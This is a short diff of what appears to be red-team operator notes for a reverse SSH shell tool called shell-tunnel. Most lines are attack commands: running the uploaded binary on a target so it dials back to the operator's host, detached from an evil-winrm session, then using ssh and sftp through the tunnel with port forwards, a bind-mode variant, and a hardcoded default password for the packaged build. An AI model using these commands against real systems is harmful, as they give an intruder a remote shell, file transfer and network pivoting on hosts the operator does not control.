@@ -59,6 +59,7 @@ The upload runs on the target and dials home; -d detaches it from an evil-winrm 
 shell-tunnel.exe -d -p <LPORT> -b 0 svc@<LHOST>
 A stock ssh client then gets the full PTY; the same session carries SFTP and the -L, -R and -D forwards:
 ssh -p THE-BIND-PORT svc@127.0.0.1
+- [ ] The handler's two-line ControlMaster workflow used first, then its exact forwarding commands in :Pb ssh-tunnels
 sftp -P THE-BIND-PORT svc@127.0.0.1
 - [ ] Bind mode instead: shell-tunnel -l -v -p <LPORT> on the target, then ssh -p <LPORT> svc@<TargetIP>
 - [ ] The packaged build is the generic one, user svc with password letmeinbrudipls (shell-tunnel -h prints both); the repo's build.sh bakes in a fresh random password, an authorized key, TLS wrapping and auto-detach
